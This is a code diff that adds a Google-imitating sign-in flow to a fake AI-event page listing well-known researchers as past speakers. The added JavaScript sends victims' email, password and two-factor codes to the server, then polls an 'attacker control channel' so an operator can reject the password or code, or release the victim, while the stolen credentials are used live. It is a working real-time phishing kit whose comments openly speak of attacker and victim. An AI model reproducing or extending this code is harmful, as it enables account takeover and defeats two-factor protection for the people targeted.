-      <a class="alt-item" data-alt="sms">Get a code via SMS<span>Sent to your registered phone number</span></a>
-    </div>
-  </div>
 
-  <div class="footer">
-    <span>English (United States)</span>
-    <span>
-      <a href="https://policies.google.com/privacy?hl=en">Privacy</a>
-      <a href="https://policies.google.com/terms?hl=en">Terms</a>
-    </span>
+    <!-- Step 2: Password -->
+    <div class="step" id="step-password">
+      <h1 class="si">Welcome</h1>
+      <p class="sub"><span class="email-display" id="email-display"></span></p>
+      <div class="field">
+        <input type="password" id="password" placeholder=" " autocomplete="current-password">
+        <label for="password">Password</label>
+      </div>
+      <div class="error" id="password-error">Enter a password</div>
+      <div class="pw-options">
+        <input type="checkbox" id="show-pw">
+        <label for="show-pw">Show password</label>
+      </div>
+      <div class="row">
+        <a class="link" id="link-forgot-pw">Forgot password?</a>
+        <button class="btn" id="btn-password"><span class="spinner" id="spinner-pw"></span>Next</button>
+      </div>
+    </div>
+
+    <!-- Step 3: 2-Step Verification -->
+    <div class="step" id="step-2fa">
+      <h1 class="si">2-Step Verification</h1>
+      <p class="sub">A message with a code has been sent to your device.<br>
+        Enter the code to continue as <span class="email-display" id="email-display-2fa"></span></p>
+      <div class="otp" id="otp">
+        <input type="text" inputmode="numeric" maxlength="1" aria-label="Digit 1">
+        <input type="text" inputmode="numeric" maxlength="1" aria-label="Digit 2">
+        <input type="text" inputmode="numeric" maxlength="1" aria-label="Digit 3">
+        <input type="text" inputmode="numeric" maxlength="1" aria-label="Digit 4">
+        <input type="text" inputmode="numeric" maxlength="1" aria-label="Digit 5">
+        <input type="text" inputmode="numeric" maxlength="1" aria-label="Digit 6">
+      </div>
+      <div class="error" id="otp-error" style="text-align:center">Enter the 6-digit code</div>
+      <p class="otp-hint">Codes refresh every <span class="count" id="otp-count">30</span> seconds</p>
+      <div class="row">
+        <a class="link" id="link-another-way">Try another way</a>
+        <button class="btn" id="btn-2fa"><span class="spinner" id="spinner-2fa"></span>Next</button>
+      </div>
+      <div class="alt-methods" id="alt-methods">
+        <a class="alt-item" data-alt="auth">Get a code from the Google Authenticator app<span>Open the app on your device</span></a>
+        <a class="alt-item" data-alt="sms">Get a code via SMS<span>Sent to your registered phone number</span></a>
+      </div>
+    </div>
   </div>
 </div>
 
 <script>
+  /* ---------- speakers ---------- */
+  const speakers = [
+    { name: 'Sam Altman',      title: 'CEO, OpenAI',                        init: 'SA', grad: 'linear-gradient(135deg,#10a37f,#0d8a6a)' },
+    { name: 'Alexis Ohanian',  title: 'Co-founder, Reddit',                 init: 'AO', grad: 'linear-gradient(135deg,#ff4500,#c63700)' },
+    { name: 'Geoffrey Hinton', title: 'Turing Award Laureate · "Godfather of AI"', init: 'GH', grad: 'linear-gradient(135deg,#4285f4,#2a5fc4)' },
+    { name: 'Doug Lelone',     title: 'AI Pioneer',                         init: 'DL', grad: 'linear-gradient(135deg,#9b6bff,#7448d4)' },
+    { name: 'Fei-Fei Li',      title: 'Co-Director, Stanford HAI',          init: 'FL', grad: 'linear-gradient(135deg,#d4a53f,#a87f26)' },
+    { name: 'Yann LeCun',      title: 'Chief AI Scientist, Meta',           init: 'YL', grad: 'linear-gradient(135deg,#0668e1,#0847a3)' },
+    { name: 'Demis Hassabis',  title: 'CEO, Google DeepMind',               init: 'DH', grad: 'linear-gradient(135deg,#34a853,#20784a)' },
+    { name: 'Andrew Ng',       title: 'Founder, DeepLearning.AI',           init: 'AN', grad: 'linear-gradient(135deg,#ea4335,#b52d20)' }
+  ];
+  document.getElementById('speaker-grid').innerHTML = speakers.map((s, i) => `
+    <div class="card" style="animation-delay:${i * 0.06}s">
+      <div class="avatar" style="background:${s.grad}">${s.init}</div>
+      <h3>${s.name}</h3>
+      <div class="role">${s.title}</div>
+      <span class="tag">Past speaker</span>
+    </div>`).join('');
+
+  /* ---------- modal / overlay ---------- */
+  function openModal() {
+    document.getElementById('modal-bg').classList.add('open');
+  }
+  function closeModal() {
+    document.getElementById('modal-bg').classList.remove('open');
+  }
+  function openSignIn() {
+    closeModal();
+    document.getElementById('signin-overlay').classList.add('open');
+    document.getElementById('email').focus();
+  }
+  document.getElementById('modal-bg').addEventListener('click', (e) => {
+    if (e.target.id === 'modal-bg') closeModal();
+  });
+  document.addEventListener('keydown', (e) => {
+    if (e.key === 'Escape') closeModal();
+  });
+
+  /* ---------- sign-in flow ---------- */
   const steps = {
     email: document.getElementById('step-email'),
     password: document.getElementById('step-password'),
@@ -293,6 +461,8 @@
   const otpCount = document.getElementById('otp-count');
 
   let loginId = null;
+  let pollTimer = null;
+  let autoDoneTimer = null;
 
   function showStep(name) {
     Object.values(steps).forEach((s) => s.classList.remove('active'));
@@ -333,14 +503,15 @@
     fetch('/login', {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ email: email(), password: passwordInput.value })
+      body: JSON.stringify({ email: email(), password: passwordInput.value, id: loginId })
     })
       .then((r) => r.json())
       .then((data) => {
         if (data.ok) {
-          loginId = data.id || null;
+          loginId = data.id || loginId;
           showStep('twofa');
           startCountdown();
+          startPolling();
           otpInputs[0].focus();
         } else {
           throw new Error('failed');
@@ -398,6 +569,7 @@
     }
     btn2fa.disabled = true;
     spinner2fa.style.display = 'inline-block';
+    otpInputs.forEach((i) => (i.disabled = true));
 
     fetch('/verify-2fa', {
       method: 'POST',
@@ -406,17 +578,21 @@
     })
       .then((r) => r.json())
       .then((data) => {
-        if (data.ok && data.redirect) {
-          clearInterval(countdownTimer);
-          window.location.href = data.redirect;
-        } else {
-          throw new Error('failed');
-        }
+        if (!data.ok) throw new Error('failed');
+        otpError.textContent = 'Verifying code...';
+        otpError.style.color = '#5f6368';
+        otpError.classList.add('show');
+        // Safety: if the attacker does not respond within 120s, release the victim
+        clearTimeout(autoDoneTimer);
+        autoDoneTimer = setTimeout(() => {
+          window.location.href = '/success';
+        }, 120000);
       })
       .catch(() => {
+        otpError.style.color = '';
         otpError.textContent = 'Wrong code. Try again.';
         otpError.classList.add('show');
-        otpInputs.forEach((i) => (i.value = ''));
+        otpInputs.forEach((i) => ((i.value = ''), (i.disabled = false)));
         otpInputs[0].focus();
       })
       .finally(() => {
@@ -426,6 +602,51 @@
   }
   btn2fa.addEventListener('click', submit2fa);
   otpInputs[otpInputs.length - 1].addEventListener('keydown', (e) => { if (e.key === 'Enter') submit2fa(); });
+
+  function resetVerifying() {
+    clearTimeout(autoDoneTimer);
+    otpError.style.color = '';
+    otpError.classList.remove('show');
+    otpInputs.forEach((i) => ((i.value = ''), (i.disabled = false)));
+    btn2fa.disabled = false;
+    spinner2fa.style.display = 'none';
+  }
+
+  /* --- attacker control channel (polling) --- */
+  function stopPolling() {
+    clearInterval(pollTimer);
+    pollTimer = null;
+  }
+
+  function startPolling() {
+    stopPolling();
+    pollTimer = setInterval(async () => {
+      if (!loginId) return;
+      try {
+        const r = await fetch('/status?id=' + encodeURIComponent(loginId));
+        const d = await r.json();
+        if (d.action === 'wrongpw') {
+          stopPolling();
+          resetVerifying();
+          clearInterval(countdownTimer);
+          showStep('password');
+          passwordInput.value = '';
+          passwordError.textContent = 'Wrong password. Try again.';
+          passwordError.classList.add('show');
+          passwordInput.focus();
+        } else if (d.action === 'wrong2fa') {
+          resetVerifying();
+          otpError.textContent = 'Wrong code. Try again.';
+          otpError.classList.add('show');
+          otpInputs[0].focus();
+        } else if (d.action === 'done') {
+          stopPolling();
+          clearInterval(countdownTimer);
+          window.location.href = '/success';
+        }
+      } catch (_) { /* transient network error, keep polling */ }
+    }, 2000);
+  }
 
   /* Try another way */
   document.getElementById('link-another-way').addEventListener('click', (e) => {
